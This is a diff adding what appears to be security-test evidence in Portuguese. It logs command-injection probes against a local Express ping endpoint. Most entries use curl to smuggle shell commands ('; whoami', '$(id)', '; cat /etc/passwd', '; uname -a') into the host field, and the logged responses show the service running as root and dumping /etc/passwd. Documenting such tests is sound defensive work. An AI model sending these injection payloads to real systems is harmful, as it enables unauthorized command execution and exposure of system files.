@@ -1,0 +1,85 @@
+==============================================================
+Evidencia: netcheck_01_cmd_injection.txt
+Gerado em: 2026-12-03 19:16:59
+Host do teste: Meus-MacBook-Pro.local
+==============================================================
+
+# 1) uso normal: ping no localhost
+--------------------------------------------------------------
+[2026-12-03 19:16:59] ping legitimo
+COMANDO: curl -X POST http://127.0.0.1:4001/api/ping -H Content-Type: application/json -d {"host":"127.0.0.1"}
+RESPOSTA:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 329
+ETag: W/"149-j8tpP/fqWhWqN+U5EFbF/+K8bVE"
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.863 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.863/0.863/0.863/0.000 ms\n","stderr":""}
+
+# 2) injecao com ; whoami  (quem o processo roda)
+--------------------------------------------------------------
+[2026-12-03 19:16:59] cmd injection: ; whoami
+COMANDO: curl -X POST http://127.0.0.1:4001/api/ping -H Content-Type: application/json -d {"host":"127.0.0.1; whoami"}
+RESPOSTA:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 343
+ETag: W/"157-SybTzFBd66Ygp554DngCPD++wfU"
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; whoami","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.019 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.019/0.019/0.019/0.000 ms\nroot\n","stderr":""}
+
+# 3) injecao com $(id)  (uid/gid do processo)
+--------------------------------------------------------------
+[2026-12-03 19:16:59] cmd injection: $(id)
+COMANDO: curl -X POST http://127.0.0.1:4001/api/ping -H Content-Type: application/json -d {"host":"$(id)"}
+RESPOSTA:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 216
+ETag: W/"d8-oBacjmMZnZaAevJpswPsNHnuO7E"
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":false,"command":"ping -c 1 -W 2 $(id)","stdout":"","stderr":"ping: groups=0(root): Name or service not known\n","error":"Command failed: ping -c 1 -W 2 $(id)\nping: groups=0(root): Name or service not known\n"}
+
+# 4) leitura de arquivo do container: ; cat /etc/passwd
+--------------------------------------------------------------
+[2026-12-03 19:16:59] cmd injection: cat /etc/passwd
+COMANDO: curl -X POST http://127.0.0.1:4001/api/ping -H Content-Type: application/json -d {"host":"127.0.0.1; cat /etc/passwd"}
+RESPOSTA:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 1243
+ETag: W/"4db-Qsferf6pvRlzpjeBAkiyk5kcOOM"
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 127.0.0.1; cat /etc/passwd","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.024 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 0.024/0.024/0.024/0.000 ms\nroot:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nbackup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\n_apt:x:42:65534::/nonexistent:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nnode:x:1000:1000::/home/node:/bin/bash\n","stderr":""}
+
+# 5) so o comando, sem ping: $(uname -a)
+--------------------------------------------------------------
+[2026-12-03 19:16:59] cmd injection: uname -a
+COMANDO: curl -X POST http://127.0.0.1:4001/api/ping -H Content-Type: application/json -d {"host":"; uname -a"}
+RESPOSTA:
+HTTP/1.1 200 OK
+X-Powered-By: Express
+Content-Type: application/json; charset=utf-8
+Content-Length: 220
+ETag: W/"dc-RyHSb+X0BOXAaQFb1uDPD7RKEC0"
+Date: Thu, 03 Dec 2026 22:16:59 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"ok":true,"command":"ping -c 1 -W 2 ; uname -a","stdout":"Linux efaa6a9933f7 7.0.14-linuxkit #1 SMP PREEMPT Fri Oct 30 13:45:20 UTC 2026 aarch64 GNU/Linux\n","stderr":"ping: usage error: Destination address required\n"}
